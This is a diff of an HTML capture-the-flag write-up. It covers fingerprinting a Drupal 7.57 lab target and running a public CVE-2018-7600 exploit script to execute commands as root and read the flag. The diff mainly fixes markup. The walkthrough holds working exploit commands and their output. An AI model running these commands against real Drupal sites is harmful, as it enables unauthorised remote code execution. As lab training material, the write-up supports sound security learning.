@@ -17,9 +17,9 @@
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
   <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600&family=Space+Grotesk:wght@400;500;600;700&display=swap" rel="stylesheet">
-  <link rel="stylesheet" href="/assets/css/style.css?v=20261229-static-ctf">
-  <link rel="stylesheet" href="/assets/css/ctf-kb.css?v=20261229-static-ctf">
-  <script src="/assets/js/ctf-writeup.js?v=20261229-static-ctf" defer></script>
+  <link rel="stylesheet" href="/assets/css/style.css?v=20261229-static-ctf2">
+  <link rel="stylesheet" href="/assets/css/ctf-kb.css?v=20261229-static-ctf2">
+  <script src="/assets/js/ctf-writeup.js?v=20261229-static-ctf2" defer></script>
   
 </head>
 <body class="kb-body" data-writeup-id="cybertalents-drop">
@@ -74,11 +74,10 @@
 <h2 id="step-by-step-walkthrough">Step-by-Step Walkthrough</h2>
 <h3 id="1-initial-web-reconnaissance-version-fingerprinting">1. Initial Web Reconnaissance &amp; Version Fingerprinting</h3>
 <p>I started by setting the target environment variable and inspecting the HTTP response headers and HTML body to identify the technology stack.</p>
-<div class="language-bash highlight">
-<span></span><code><span class="nb">export</span><span class="w"> </span><span class="nv">TARGET</span><span class="o">=</span><span class="s2">"http://cdcamol2z7oimz50gm73pw5yfqzqw5l3n1jwfqz6o-web.cybertalentslabs.com"</span>
+<div class="language-bash highlight"><pre><span></span><code><span class="nb">export</span><span class="w"> </span><span class="nv">TARGET</span><span class="o">=</span><span class="s2">"http://cdcamol2z7oimz50gm73pw5yfqzqw5l3n1jwfqz6o-web.cybertalentslabs.com"</span>
 
 curl<span class="w"> </span>-i<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">"</span>
-</code></div>
+</code></pre></div>
 <p>Key findings from the headers and markup:</p>
 <ul>
 <li><strong>Web Server:</strong> nginx/1.27.1</li>
@@ -86,12 +85,11 @@ curl<span class="w"> </span>-i<span class="w"> </span><span class="s2">"</span><
 <li><strong>CMS &amp; Theme:</strong> Drupal 7, using the default Bartik theme</li>
 </ul>
 <p>Next, I checked common Drupal files and endpoints to confirm the exact version and exposed paths.</p>
-<div class="language-bash highlight">
-<span></span><code>curl<span class="w"> </span>-i<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/CHANGELOG.txt"</span>
+<div class="language-bash highlight"><pre><span></span><code>curl<span class="w"> </span>-i<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/CHANGELOG.txt"</span>
 curl<span class="w"> </span>-i<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/core/CHANGELOG.txt"</span>
 curl<span class="w"> </span>-i<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/user/login"</span>
 curl<span class="w"> </span>-i<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/robots.txt"</span>
-</code></div>
+</code></pre></div>
 <ul>
 <li><code>/CHANGELOG.txt</code> returned HTTP 200 and listed Drupal 7.57.</li>
 <li><code>/core/CHANGELOG.txt</code> returned HTTP 404, matching the Drupal 7 directory layout rather than Drupal 8+.</li>
@@ -100,13 +98,11 @@ curl<span class="w"> </span>-i<span class="w"> </span><span class="s2">"</span><
 <h3 id="2-exploiting-cve-2018-7600-for-command-execution">2. Exploiting CVE-2018-7600 for Command Execution</h3>
 <p>With Drupal 7.57 confirmed, I used <code>exploit_cve_2018_7600.py</code> to poison the password-reset form, retrieve the resulting <code>form_build_id</code>, and trigger command execution through the AJAX file path.</p>
 <p>First, I checked the working directory and current user context:</p>
-<div class="language-bash highlight">
-<span></span><code>python3<span class="w"> </span>exploit_cve_2018_7600.py<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-c<span class="w"> </span><span class="s2">"/bin/bash2 -p -c 'pwd'"</span>
+<div class="language-bash highlight"><pre><span></span><code>python3<span class="w"> </span>exploit_cve_2018_7600.py<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-c<span class="w"> </span><span class="s2">"/bin/bash2 -p -c 'pwd'"</span>
 python3<span class="w"> </span>exploit_cve_2018_7600.py<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-c<span class="w"> </span><span class="s2">"/bin/bash2 -p -c 'whoami'"</span>
-</code></div>
+</code></pre></div>
 <p>Sample output:</p>
-<div class="language-text highlight">
-<span></span><code>=============================================================================
+<div class="language-text highlight"><pre><span></span><code>=============================================================================
 |          DRUPAL 7 &lt;= 7.57 REMOTE CODE EXECUTION (CVE-2018-7600)           |
 |                              by pimps                                     |
 =============================================================================
@@ -116,33 +112,29 @@ python3<span class="w"> </span>exploit_cve_2018_7600.py<span class="w"> </span><
 [*] Triggering exploit to execute: /bin/bash2 -p -c 'pwd'
 
 /var/www/html
-</code></div>
-<div class="language-text highlight">
-<span></span><code>[*] Poisoning a form and including it in cache.
+</code></pre></div>
+<div class="language-text highlight"><pre><span></span><code>[*] Poisoning a form and including it in cache.
 [*] Poisoned form ID: form-2lvpWkP1xYJxfYPiUkMNGvitK5a_hVpXKu659JcHXVM
 [*] Triggering exploit to execute: /bin/bash2 -p -c 'whoami'
 
 root
-</code></div>
+</code></pre></div>
 <p><strong>Analysis:</strong> The command executed under the root user context, meaning no separate local privilege-escalation step was needed once remote code execution succeeded.</p>
 <h3 id="3-locating-and-reading-the-flag">3. Locating and Reading the Flag</h3>
 <p>I inspected the filesystem root (<code>/</code>) and then <code>/root</code> to locate the flag file.</p>
-<div class="language-bash highlight">
-<span></span><code>python3<span class="w"> </span>exploit_cve_2018_7600.py<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-c<span class="w"> </span><span class="s2">"/bin/bash2 -p -c 'cd / &amp;&amp; ls'"</span>
+<div class="language-bash highlight"><pre><span></span><code>python3<span class="w"> </span>exploit_cve_2018_7600.py<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-c<span class="w"> </span><span class="s2">"/bin/bash2 -p -c 'cd / &amp;&amp; ls'"</span>
 python3<span class="w"> </span>exploit_cve_2018_7600.py<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-c<span class="w"> </span><span class="s2">"/bin/bash2 -p -c 'cd /root &amp;&amp; ls'"</span>
-</code></div>
+</code></pre></div>
 <p>Output from <code>/root</code>:</p>
-<div class="language-text highlight">
-<span></span><code>[*] Poisoning a form and including it in cache.
+<div class="language-text highlight"><pre><span></span><code>[*] Poisoning a form and including it in cache.
 [*] Poisoned form ID: form-tRj1WKHyhKnrWunkh091Gabi1B3EIGq8iWR84a0zIoY
 [*] Triggering exploit to execute: /bin/bash2 -p -c 'cd /root &amp;&amp; ls'
 
 flag.txt
-</code></div>
+</code></pre></div>
 <p>Finally, I read <code>/root/flag.txt</code> to complete the challenge:</p>
-<div class="language-bash highlight">
-<span></span><code>python3<span class="w"> </span>exploit_cve_2018_7600.py<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-c<span class="w"> </span><span class="s2">"/bin/bash2 -p -c 'cd /root &amp;&amp; ls &amp;&amp; cat flag.txt'"</span>
-</code></div>
+<div class="language-bash highlight"><pre><span></span><code>python3<span class="w"> </span>exploit_cve_2018_7600.py<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-c<span class="w"> </span><span class="s2">"/bin/bash2 -p -c 'cd /root &amp;&amp; ls &amp;&amp; cat flag.txt'"</span>
+</code></pre></div>
 <ul>
 <li><strong>Flag:</strong> <code>flag{REDACTED}</code></li>
 </ul>
